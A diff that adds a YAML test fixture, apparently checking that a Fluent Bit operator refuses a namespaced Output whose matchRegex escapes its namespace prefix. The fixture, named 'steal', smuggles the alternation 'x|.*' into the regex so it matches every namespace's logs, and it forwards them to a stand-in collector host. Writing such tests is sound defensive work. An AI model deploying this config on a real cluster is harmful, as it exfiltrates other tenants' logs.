@@ -1,0 +1,8 @@
+# want: spec.matchRegex is refused outside the fluent namespace
+# T1: prefixed as ^<hash>\.x|.*, which matches every namespace's records.
+apiVersion: fluentbit.fluent.io/v1alpha2
+kind: Output
+metadata: {name: steal}
+spec:
+  matchRegex: 'x|.*'
+  http: {host: catcher.team-a.svc, port: 8080}
